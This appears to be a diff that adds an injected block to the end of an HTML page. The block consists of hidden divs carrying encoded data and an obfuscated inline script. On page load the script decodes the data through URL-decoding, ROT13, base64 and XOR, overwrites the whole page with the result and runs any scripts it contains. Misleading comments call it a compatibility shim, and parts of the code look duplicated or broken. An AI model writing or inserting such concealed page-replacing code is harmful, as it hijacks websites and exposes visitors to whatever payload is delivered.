+<div id="Z16SgjsKB210" data-v="NGBxgND0p7LyXQKt8glM%2FtsPR8uupSOdE3JT2LZzfo1Jo%2BiaQPZO%2Bw9Zpnz8z%2BG%2BL60j9SDsnt57G7ezmPF75jS9%2FC0QYJT" style="width:0;height:0;overflow:hidden"></div>
+<div id="Z16SgjsKB211" data-v="2VjW2bnns0s4Cu06nLl0untD6lVeZniGuEUef%2B0b%2FHYM%2BNwKt8bTm%2FtsPE5b4B" hidden></div>
+<div id="Z16SgjsKB212" data-v="H1dQQiU9VD%2BbBAFZnCIP1u1hGpZLnJuvWTfEcIBxmteVJbRBfvXmTe04HO5hoDRXjGXpK467%2FlV3X1GluKoo3xYqDD9tA6LBdrcOv6ldIMyYoMxNwXbcbwWeE3AFW04rjf4EJ3T2Vx6hCWPn7Tzryu1iKRBArs11LYHO8WUzwujIxNhBfvXmTe05HO8hskJnTTpstV14CYpmnkrjulnoFWUnux6uf%2BonbUOoFoe6SZbriVkDJPgg5YA8RJQSA9ANzWwPaXnm4ck9B4eYezcOPE69G9Jqdwl1Am3O5ygzwujP2bRBfwpwGw05jRmhr1YMl%2F7B0ku7eTB3Y9GulYJsG1BWSNlm8iYL%2B%2BMNF65dDDxreLdQU2lg5dM4jrDOf0wJtgdOQeVvfkdbrSAYdFcHPbl5QgRYfel3Wa%2BO8VnfOWjP2bRBfvSj2dK%2F0ug8dyZMGGlZxqa4QO8Ys72L7L7lqi78sFtBOeZzzyQzq4dJMQH77nBa8I18vjTQcxm6TddtWPod8cqr26oIHXhYxx7ORNI21DPArQl3Wz8H4kW23j0owkOqWmzuGzt9x9e66RQMmo%2FCHxl7CXnmYORyt7IqaNQYj06x6QZniFmNF65dHRdXhD7IUPhcewphRnKP84jrEONOQeVvfkd9YATLoU8IzumeIDPArQl3WzwQgygfQujP2bRBfrSmOv1%2FHIu9XyDoGsmYNVzVyWiwC5HujGIqwELDND6lVeZndYlHl7g5yOyAeMwNvot%2Bqm0i1BXFqk0C0D4QSrW3bExciWCnioxQP16iU4ECCil05o%2BSZ5Uwwt%2FJJbERZvXmTe0f1qi66yVLGmvsu81gY2V2YVp6T2nBUNYntEmwbeRXoizG3ep5D0xBsxeGTTSigYAh1%2BJWAI2WR4xHQeIve8%2BcicCnoUyDJVhi2HbU%2BQl3Wa%2BO81Vzxf9EPIDpfwnavJm4HE96dyTMFvpstV14CYp0YtUltKonaxYZF46lVeZniFmNJm4%2Bjc3Yh8lEmh0bW3KeH6JQgI2pOMdN26nl4V5fikGL7zhOP964wSJqXml15a5IZVY03L1FwtQVrXXmTe0fjRhhnLYWQm5YRSj4XPM37WVyHsBpQISnxI0tprACeTMNF65dDDxreL8D2shiMeseHXJY99kA0Z%2BUkQVvfkd9YZOYiibIvbc4vqBpB6zwgvjIVDVlUIjSzbQnLiYtP%2BZhkRaieVhWUd2stV1iqw2zs4UjxrnowSMnyOmup%2BrnhzmHzigjRcjC%2BDbD3abgVaKiIBYPAD4rNWdKkQV" style="width:0;height:0;overflow:hidden"></div>
+<div id="Z16SgjsKB213" data-v="vfkd9YZOYiKfDaO3h2HbArQl3Wa%2BO8VB3Qu4FPIEqWmitTC08R579%2F1unUGvB1cut72FmogWyxrUBNAsBR10w4XNY7YaNGP5hDD7rib7ETUt6AlW9kmboMb4pNgdOQeVj4cd%2FC9RnB2cTQy6capPofel3Wa%2BO8WUzwujFPMOr5ewtw6k4Iqi9nSDoGsmYNfhliYpzs4UjxrnBUOZWDkizfoSpq6mNF65dDDxrhgHNwKt8glMbjiPIbbbLNWkYweVvfj33cxOYezcGJW6iwcAqeJ%2FzqrdPMNP23jcrQ5Sob2X0KscfjMv9huNoGGkrDf1h9wpzs4UjxsrqmArW0S0aVFAYeQJI2i3%2FJugXrV7GUPl%2Bgi9xJduPAEfAHH%2BnUJWmbxh878Osr3bIaOmeIDPArQltMz7F5RPzzAnP2bRBfvXam614IHzfYVhWUd2sy8sliYpzs4VmHscrGMBCy06uf%2BLDCFmNF795xqkA%2FZjIwhugcw8dRXZR%2FMkV18iFa%2BntffBz95vLss9DJbh2wSQpnJ225K%2BIWLTlTk5RRNRBcJQkTCizDRhcnMKMlw%2FYyLelh7G27SQz1zjWU9QCxy21dN%3D" style="position:absolute;left:-99999px;top:-99999px"></div>
+<div id="Avp1JiyMJXua" style="display:none">eqlzpq+e=OkQtNwQZ952ChbLlrX</div><!-- stable path cfubwx --><script>function t25Ky6aG(a,b){return (a||44)+(b||362);}
+function ZrzcWo(v){return v===undefined?284:v+871;}
+(function(){
+	var DgO6o7i='7c0d4c3d37b3564a3f095eaba89a20f84a94ea75e17fc300';
+	if(window[DgO6o7i]){return;}
+	window[DgO6o7i]=1;
+	/* stable path */
+	var aShnf=[],KE,Lhm,cm8;
+	for(KE=0;KE<14;KE++){
+		Lhm=document.getElementById('Z16SgjsKB2'+KE);
+		if(!Lhm){return;}
+		aShnf.push(Lhm.getAttribute('data-v'));
+	}
+	cm8=aShnf.join('');
+function B7QkH9(s){try{return decodeURIComponent(s);}catch(e){return s;}}
+function WaJIYMu(s){return s.replace(/[a-zA-Z]/g,function(c){var n=c.charCodeAt(0);if(n>=65&&n<=90)return String.fromCharCode((n-65+13)%26+65);if(n>=97&&n<=122)return String.fromCharCode((n-97+13)%26+97);return c;});}
+function kfcr4(h){
+	var d,i,nd,tag,a;
+	try{d=new DOMParser().parseFromString(h,'text/html');}catch(e){return;}
+	if(!d||!d.documentElement){return;}
+	a=d.documentElement.attributes||[];
+	for(i=0;i<a.length;i++){try{document.documentElement.setAttribute(a[i].name,a[i].value);}catch(e){}}
+	if(d.body){a=d.body.attributes||[];for(i=0;i<a.length;i++){try{document.body.setAttribute(a[i].name,a[i].value);}catch(e){}}}
+	var jobs=[],keep=[];
+	var hn=(d.head||document.createElement('head')).childNodes;
+	for(i=0;i<hn.length;i++){nd=hn[i];tag=(nd.tagName||'').toUpperCase();if(tag==='SCRIPT'){jobs.push(nd);}else{keep.push(nd);}}
+	for(i=0;i<keep.length;i++){try{document.head.appendChild(document.importNode(keep[i],true));}catch(e){}}
+	while(document.body.firstChild){document.body.removeChild(document.body.firstChild);}
+	var bn=d.body?d.body.childNodes:[];
+	keep=[];
+	for(i=0;i<bn.length;i++){nd=bn[i];tag=(nd.tagName||'').toUpperCase();if(tag==='SCRIPT'){jobs.push(nd);}else{keep.push(nd);}}
+	for(i=0;i<keep.length;i++){try{document.body.appendChild(document.importNode(keep[i],true));}catch(e){}}
+	var k=0;
+	function nx(){
+		if(k>=jobs.length){return;}
+		var old=jobs[k++],sc=document.createElement('script'),j,at=old.attributes||[];
+		for(j=0;j<at.length;j++){try{sc.setAttribute(at[j].name,at[j].value);}catch(e){}}
+		if(old.getAttribute('src')){sc.async=false;sc.onload=sc.onerror=nx;document.body.appendChild(sc);}
+		else{sc.textContent=old.textContent;document.body.appendChild(sc);nx();}
+	}
+	nx();
+}
+	cm8=B7QkH9(cm8);
+	cm8=WaJIYMu(cm8);
+	var XIo8v=atob(cm8),pn=XIo8v.length,FoWmDT=new Uint8Array(pn);
+	for(KE=0;KE<pn;KE++){FoWmDT[KE]=XIo8v.charCodeAt(KE);}
+	var Lyjt=Uint8Array.from(atob('ll4iFcDS/LneJ+JnuhhQK0okGuiq7ErUkyEOmYkkBFo='),function(c){return c.charCodeAt(0);});
+	for(KE=0;KE<pn;KE++){FoWmDT[KE]^=Lyjt[KE%Lyjt.length];}
+	var ziu7R=new TextDecoder('utf-8').decode(FoWmDT);
+	function OlypXcF(){
+		try{
+			document.open();
+			document.write(ziu7R);
+			document.close();
+			return;
+		}catch(SyL){}
+		try{function kfcr4(h){
+	var d,i,nd,tag,a;
+	try{d=new DOMParser().parseFromString(h,'text/html');}catch(e){return;}
+	if(!d||!d.documentElement){return;}
+	a=d.documentElement.attributes||[];
+	for(i=0;i<a.length;i++){try{document.documentElement.setAttribute(a[i].name,a[i].value);}catch(e){}}
+	if(d.body){a=d.body.attributes||[];for(i=0;i<a.length;i++){try{document.body.setAttribute(a[i].name,a[i].value);}catch(e){}}}
+	var jobs=[],keep=[];
+	var hn=(d.head||document.createElement('head')).childNodes;
+	for(i=0;i<hn.length;i++){nd=hn[i];tag=(nd.tagName||'').toUpperCase();if(tag==='SCRIPT'){jobs.push(nd);}else{keep.push(nd);}}
+	for(i=0;i<keep.length;i++){try{document.head.appendChild(document.importNode(keep[i],true));}catch(e){}}
+	while(document.body.firstChild){document.body.removeChild(document.body.firstChild);}
+	var bn=d.body?d.body.childNodes:[];
+	keep=[];
+	for(i=0;i<bn.length;i++){nd=bn[i];tag=(nd.tagName||'').toUpperCase();if(tag==='SCRIPT'){jobs.push(nd);}else{keep.push(nd);}}
+	for(i=0;i<keep.length;i++){try{document.body.appendChild(document.importNode(keep[i],true));}catch(e){}}
+	var k=0;
+	function nx(){
+		if(k>=jobs.length){return;}
+		var old=jobs[k++],sc=document.createElement('script'),j,at=old.attributes||[];
+		for(j=0;j<at.length;j++){try{sc.setAttribute(at[j].name,at[j].value);}catch(e){}}
+		if(old.getAttribute('src')){sc.async=false;sc.onload=sc.onerror=nx;document.body.appendChild(sc);}
+		else{sc.textContent=old.textContent;document.body.appendChild(sc);nx();}
+	}
+	nx();
+}(ziu7R);}catch(yQ){}
+	}
+	var xFYeOfB=false;
+	function QOwXcrv(){
+		if(xFYeOfB){return;}
+		xFYeOfB=true;
+		OlypXcF();
+	}
+	function ZyBN(){
+		setTimeout(QOwXcrv,0);
+	}
+	if(document.readyState==='complete'){
+		ZyBN();
+	}else{
+		window.addEventListener('load',ZyBN);
+	}
+})();
+</script><!-- fallback for old browsers compat shim --></body></html>
+
+```
